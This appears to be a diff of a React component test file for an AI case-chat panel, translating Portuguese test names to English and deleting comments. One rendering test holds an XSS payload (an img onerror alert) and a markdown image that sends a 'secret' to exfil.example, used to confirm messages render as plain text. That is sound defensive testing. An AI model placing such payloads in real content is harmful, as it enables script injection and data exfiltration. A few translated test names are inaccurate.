@@ -16,7 +16,7 @@ vi.mock("@/hooks/ai/useCaseChat", () => ({
 
 import { CaseChatPanel } from "@/app/app/ai/cases/_components/CaseChatPanel";
 
-const ESTADO_BOM: CaseChatData["estado"] = {
+const STATE_GOOD: CaseChatData["estado"] = {
   caso_obsoleto: false,
   contato_bloqueado: false,
   contato_anonimizado: false,
@@ -24,17 +24,17 @@ const ESTADO_BOM: CaseChatData["estado"] = {
   ia_configurada: true,
 };
 
-function dados(over: Partial<CaseChatData> = {}): CaseChatData {
+function dataLocal(over: Partial<CaseChatData> = {}): CaseChatData {
   return {
     mensagens: [],
     persona: { fonte: "agente_do_caso", nome: "Ana", motivo: null },
-    estado: ESTADO_BOM,
+    estado: STATE_GOOD,
     ...over,
   };
 }
 
-/** O hook devolve `useQuery`; só três campos importam para a tela. */
-function comChat(data: CaseChatData | undefined, over: Record<string, unknown> = {}) {
+
+function withChat(data: CaseChatData | undefined, over: Record<string, unknown> = {}) {
   useCaseChatMock.mockReturnValue({ data, isLoading: false, error: null, ...over });
 }
 
@@ -49,9 +49,9 @@ beforeEach(() => {
   askState.error = null;
 });
 
-describe("CaseChatPanel — os rótulos que NÃO podem colidir com os e2e obrigatórios", () => {
-  it("o botão chama Perguntar (nunca Enviar) e o campo tem placeholder próprio", () => {
-    comChat(dados());
+describe("CaseChatPanel — the labels that CANNOT collide with the required e2e", () => {
+  it("the button is called Ask (never Send) and the field has its own placeholder", () => {
+    withChat(dataLocal());
     pintar();
 
     expect(screen.getByRole("button", { name: "Ask" })).toBeInTheDocument();
@@ -63,9 +63,9 @@ describe("CaseChatPanel — os rótulos que NÃO podem colidir com os e2e obriga
   });
 });
 
-describe("CaseChatPanel — o que a tela promete sobre si mesma", () => {
-  it("diz, de forma permanente, que a conversa é interna e que a IA não age", () => {
-    comChat(dados());
+describe("CaseChatPanel — what the screen promises about itself", () => {
+  it("permanently says that the conversation is internal and that the AI does not act", () => {
+    withChat(dataLocal());
     pintar();
     expect(
       screen.getByText(
@@ -74,10 +74,10 @@ describe("CaseChatPanel — o que a tela promete sobre si mesma", () => {
     ).toBeInTheDocument();
   });
 
-  it("diz que a pergunta do colega demora alguns segundos para aparecer", () => {
-    // A thread atualiza por consulta periódica (15s), não por push. Sem a frase,
-    // dois atendentes no mesmo caso acham que o outro não perguntou nada.
-    comChat(dados());
+  it("says that the colleague's question takes a few seconds to appear", () => {
+
+
+    withChat(dataLocal());
     pintar();
     expect(
       screen.getByText("Your colleagues' questions appear here within a few seconds."),
@@ -85,9 +85,9 @@ describe("CaseChatPanel — o que a tela promete sobre si mesma", () => {
   });
 });
 
-describe("CaseChatPanel — vazio", () => {
-  it("convida a perguntar antes de decidir e oferece três perguntas prontas", () => {
-    comChat(dados({ mensagens: [] }));
+describe("CaseChatPanel — empty", () => {
+  it("invites you to ask questions before deciding and offers three ready-made questions", () => {
+    withChat(dataLocal({ mensagens: [] }));
     pintar();
 
     expect(screen.getByText("Ask before deciding.")).toBeInTheDocument();
@@ -96,10 +96,10 @@ describe("CaseChatPanel — vazio", () => {
     expect(screen.getByRole("button", { name: "What changes if I close this now?" })).toBeInTheDocument();
   });
 
-  it("a sugestão PREENCHE o campo e não gasta uma chamada paga", async () => {
-    // Clique acidental numa sugestão que enviasse sozinha custaria dinheiro da
-    // chave do self-hoster. Preencher deixa a pessoa revisar antes.
-    comChat(dados({ mensagens: [] }));
+  it("the suggestion FILLS in the field and does not waste a paid call", async () => {
+
+
+    withChat(dataLocal({ mensagens: [] }));
     pintar();
 
     await userEvent.click(screen.getByRole("button", { name: "What has the client already tried?" }));
@@ -111,9 +111,9 @@ describe("CaseChatPanel — vazio", () => {
   });
 });
 
-describe("CaseChatPanel — instalação fresca, sem chave de IA", () => {
-  it("some com o campo e com as sugestões, e diz onde configurar", () => {
-    comChat(dados({ estado: { ...ESTADO_BOM, ia_configurada: false } }));
+describe("CaseChatPanel — fresh install, no AI key", () => {
+  it("add the field and the suggestions, and tell you where to configure", () => {
+    withChat(dataLocal({ estado: { ...STATE_GOOD, ia_configurada: false } }));
     pintar();
 
     expect(screen.queryByPlaceholderText("Ask the AI about this case…")).not.toBeInTheDocument();
@@ -134,9 +134,9 @@ describe("CaseChatPanel — instalação fresca, sem chave de IA", () => {
   });
 });
 
-describe("CaseChatPanel — recusas e avisos sobre o contato", () => {
-  it("contato anonimizado: o campo some e a frase explica que a recusa é a pedido dele", () => {
-    comChat(dados({ estado: { ...ESTADO_BOM, contato_anonimizado: true } }));
+describe("CaseChatPanel — refusals and warnings about contact", () => {
+  it("anonymized contact: the field disappears and the sentence explains that the refusal is at his request", () => {
+    withChat(dataLocal({ estado: { ...STATE_GOOD, contato_anonimizado: true } }));
     pintar();
 
     expect(screen.queryByPlaceholderText("Ask the AI about this case…")).not.toBeInTheDocument();
@@ -147,8 +147,8 @@ describe("CaseChatPanel — recusas e avisos sobre o contato", () => {
     ).toBeInTheDocument();
   });
 
-  it("contato bloqueado: dá para entender o caso, mas a tela avisa que nada sai para ele", () => {
-    comChat(dados({ estado: { ...ESTADO_BOM, contato_bloqueado: true } }));
+  it("contact blocked: you can understand the case, but the screen warns that nothing is coming to it", () => {
+    withChat(dataLocal({ estado: { ...STATE_GOOD, contato_bloqueado: true } }));
     pintar();
 
     expect(
@@ -156,16 +156,16 @@ describe("CaseChatPanel — recusas e avisos sobre o contato", () => {
         "This contact asked not to receive messages. You can review the case here, but nothing can be sent to them.",
       ),
     ).toBeInTheDocument();
-    // Bloqueado NÃO é recusa: perguntar continua valendo.
+
     expect(screen.getByRole("button", { name: "Ask" })).toBeInTheDocument();
   });
 });
 
-describe("CaseChatPanel — quem está respondendo", () => {
-  it("agente pausado: a faixa diz que quem responde é o assistente padrão, e por quê", () => {
-    // Sem esta faixa, a promessa da feature ("pergunte à IA que ABRIU o caso")
-    // é quebrada em silêncio: outra voz responde e ninguém sabe.
-    comChat(dados({ persona: { fonte: "padrao_da_organizacao", nome: null, motivo: "pausado" } }));
+describe("CaseChatPanel — who is responding", () => {
+  it("agent paused: the banner says that the answerer is the default assistant, and why", () => {
+
+
+    withChat(dataLocal({ persona: { fonte: "padrao_da_organizacao", nome: null, motivo: "pausado" } }));
     pintar();
 
     expect(screen.getByText(/The AI that opened this case is no longer active/)).toBeInTheDocument();
@@ -177,16 +177,16 @@ describe("CaseChatPanel — quem está respondendo", () => {
     ).toBeInTheDocument();
   });
 
-  it("agente no ar: nenhuma faixa de substituição aparece", () => {
-    comChat(dados());
+  it("agent in the air: no replacement track appears", () => {
+    withChat(dataLocal());
     pintar();
     expect(screen.queryByText(/The AI that opened this case is no longer active/)).not.toBeInTheDocument();
   });
 });
 
-describe("CaseChatPanel — o atendimento mudou debaixo do caso", () => {
-  it("obsoleto: a faixa diz que a conversa abaixo pode não ser a que gerou o caso", () => {
-    comChat(dados({ estado: { ...ESTADO_BOM, caso_obsoleto: true } }));
+describe("CaseChatPanel — service has changed under the case", () => {
+  it("obsolete: the banner says that the conversation below may not be the one that led to the case", () => {
+    withChat(dataLocal({ estado: { ...STATE_GOOD, caso_obsoleto: true } }));
     pintar();
     expect(
       screen.getByText(
@@ -195,16 +195,16 @@ describe("CaseChatPanel — o atendimento mudou debaixo do caso", () => {
     ).toBeInTheDocument();
   });
 
-  it("desconhecido (null): a tela admite que não deu para conferir, em vez de afirmar que está tudo bem", () => {
-    comChat(dados({ estado: { ...ESTADO_BOM, caso_obsoleto: null } }));
+  it("unknown (null): the screen admits that it was not possible to check, instead of stating that everything is fine", () => {
+    withChat(dataLocal({ estado: { ...STATE_GOOD, caso_obsoleto: null } }));
     pintar();
     expect(screen.getByText("Couldn't check whether the conversation changed.")).toBeInTheDocument();
   });
 });
 
-describe("CaseChatPanel — conversa de outra pessoa", () => {
-  it("404 do chat com o caso na tela vira a frase de quem pedir acompanhamento", () => {
-    comChat(undefined, {
+describe("CaseChatPanel — someone else's conversation", () => {
+  it("404 from the chat with the case on the screen becomes the phrase for those asking for follow-up", () => {
+    withChat(undefined, {
       error: new ApiError(404, "not_found", undefined, "req-1", "Case not found."),
     });
     pintar();
@@ -219,7 +219,7 @@ describe("CaseChatPanel — conversa de outra pessoa", () => {
 });
 
 describe("CaseChatPanel — a thread", () => {
-  const TURNO: CaseChatData["mensagens"] = [
+  const SHIFT: CaseChatData["mensagens"] = [
     {
       id: "m-1",
       turn_id: "t-1",
@@ -246,26 +246,26 @@ describe("CaseChatPanel — a thread", () => {
     },
   ];
 
-  it("mostra pergunta e resposta com autor, e o leitor de tela recebe a chegada", () => {
-    comChat(dados({ mensagens: TURNO }));
+  it("shows question and answer with author, and the screen reader receives the arrival", () => {
+    withChat(dataLocal({ mensagens: SHIFT }));
     pintar();
 
     const thread = screen.getByRole("log");
     expect(thread).toHaveAttribute("aria-live", "polite");
     expect(within(thread).getByText("Team question")).toBeInTheDocument();
     expect(within(thread).getByText("Why didn't the AI resolve this on its own?")).toBeInTheDocument();
-    // O nome da persona identifica QUEM respondeu — a promessa da feature.
+
     expect(within(thread).getByText("Ana")).toBeInTheDocument();
     expect(
       within(thread).getByText("O desconto pedido passa do limite da política."),
     ).toBeInTheDocument();
   });
 
-  it("o corpo da mensagem é TEXTO, nunca marcação interpretada", () => {
+  it("the body of the message is TEXT, never interpreted markup", () => {
     const veneno = '<img src=x onerror="alert(1)"> ![](https://exfil.example/?q=segredo)';
-    comChat(
-      dados({
-        mensagens: [{ ...TURNO[1]!, id: "m-3", body: veneno }],
+    withChat(
+      dataLocal({
+        mensagens: [{ ...SHIFT[1]!, id: "m-3", body: veneno }],
       }),
     );
     pintar();
@@ -275,10 +275,10 @@ describe("CaseChatPanel — a thread", () => {
     expect(thread.querySelector("img")).toBeNull();
   });
 
-  it("linha da IA que falhou mostra a FRASE do motivo, nunca o código cru", () => {
-    comChat(
-      dados({
-        mensagens: [{ ...TURNO[1]!, id: "m-4", body: null, error_code: "llm_not_configured" }],
+  it("failed AI line shows the reason PHRASE, never the raw code", () => {
+    withChat(
+      dataLocal({
+        mensagens: [{ ...SHIFT[1]!, id: "m-4", body: null, error_code: "llm_not_configured" }],
       }),
     );
     pintar();
@@ -291,13 +291,13 @@ describe("CaseChatPanel — a thread", () => {
     expect(screen.queryByText("llm_not_configured")).not.toBeInTheDocument();
   });
 
-  it("linha apagada pela LGPD diz que foi apagada, em vez de sumir sem explicação", () => {
-    // A cascata zera `body` e carimba `redacted_at`. Uma bolha vazia faria
-    // parecer defeito; a frase diz que foi a pedido do contato.
-    comChat(
-      dados({
+  it("line deleted by LGPD says it was deleted, instead of disappearing without explanation", () => {
+
+
+    withChat(
+      dataLocal({
         mensagens: [
-          { ...TURNO[0]!, id: "m-5", body: null, redacted_at: "2026-07-21T10:00:00.000Z" },
+          { ...SHIFT[0]!, id: "m-5", body: null, redacted_at: "2026-07-21T10:00:00.000Z" },
         ],
       }),
     );
@@ -306,10 +306,10 @@ describe("CaseChatPanel — a thread", () => {
   });
 });
 
-describe("CaseChatPanel — pensando", () => {
-  it("anuncia a espera, desabilita o botão e não deixa perguntar de novo", () => {
+describe("CaseChatPanel — thinking", () => {
+  it("announces the wait, disables the button and does not let it ask again", () => {
     askState.isPending = true;
-    comChat(dados());
+    withChat(dataLocal());
     pintar();
 
     expect(screen.getByText("The AI is reading the case…")).toBeInTheDocument();
@@ -317,8 +317,8 @@ describe("CaseChatPanel — pensando", () => {
   });
 });
 
-describe("CaseChatPanel — falhas da pergunta", () => {
-  it("erro do provedor: a frase da rota fica visível e o código do pedido vira anexo copiável", () => {
+describe("CaseChatPanel — question failures", () => {
+  it("provider error: the route phrase is visible and the order code becomes a copyable attachment", () => {
     askState.error = new ApiError(
       422,
       "orcamento_esgotado",
@@ -326,7 +326,7 @@ describe("CaseChatPanel — falhas da pergunta", () => {
       "req-42",
       "The AI stopped because this month's spend hit the defined limit. Adjust it in AI Usage › Budget.",
     );
-    comChat(dados());
+    withChat(dataLocal());
     pintar();
 
     expect(
@@ -334,11 +334,11 @@ describe("CaseChatPanel — falhas da pergunta", () => {
         "The AI stopped because this month's spend hit the defined limit. Adjust it in AI Usage › Budget.",
       ),
     ).toBeInTheDocument();
-    // O id é ANEXO, não a mensagem: quem lê não sabe o que é um uuid.
+
     expect(screen.getByText("req-42").tagName).toBe("CODE");
   });
 
-  it("429: a frase fala com quem perguntou, não com quem opera o servidor", () => {
+  it("429: the sentence speaks to the person who asked, not to the person operating the server", () => {
     askState.error = new ApiError(
       429,
       "rate_limited",
@@ -346,7 +346,7 @@ describe("CaseChatPanel — falhas da pergunta", () => {
       "req-9",
       "Too many questions in a row. Try again in a minute.",
     );
-    comChat(dados());
+    withChat(dataLocal());
     pintar();
 
     expect(
@@ -354,9 +354,9 @@ describe("CaseChatPanel — falhas da pergunta", () => {
     ).toBeInTheDocument();
   });
 
-  it("falha sem ApiError (rede caiu) não deixa a tela muda", () => {
+  it("failure without ApiError (network down) does not leave the screen mute", () => {
     askState.error = new Error("Failed to fetch");
-    comChat(dados());
+    withChat(dataLocal());
     pintar();
 
     expect(
@@ -367,15 +367,15 @@ describe("CaseChatPanel — falhas da pergunta", () => {
   });
 });
 
-describe("CaseChatPanel — mandar a pergunta", () => {
-  it("Ctrl+Enter envia; Enter sozinho quebra linha", async () => {
-    // A pergunta costuma ter duas frases. `Enter` que envia transformaria a
-    // segunda frase numa segunda chamada paga.
-    comChat(dados());
+describe("CaseChatPanel — send the question", () => {
+  it("Ctrl+Enter send; Enter alone breaks line", async () => {
+
+
+    withChat(dataLocal());
     pintar();
 
-    const campo = screen.getByPlaceholderText("Ask the AI about this case…");
-    await userEvent.click(campo);
+    const field = screen.getByPlaceholderText("Ask the AI about this case…");
+    await userEvent.click(field);
     await userEvent.keyboard("Por que travou?");
     await userEvent.keyboard("{Enter}");
     expect(mutateMock).not.toHaveBeenCalled();
@@ -388,10 +388,10 @@ describe("CaseChatPanel — mandar a pergunta", () => {
     });
   });
 
-  it("o botão fica desabilitado enquanto a pergunta é curta demais para valer uma chamada", async () => {
-    // A rota exige 3 caracteres. Deixar o botão vivo produziria um 422 que a
-    // pessoa não tem como entender.
-    comChat(dados());
+  it("the button is disabled while the question is too short to be worth a call", async () => {
+
+
+    withChat(dataLocal());
     pintar();
 
     expect(screen.getByRole("button", { name: "Ask" })).toBeDisabled();
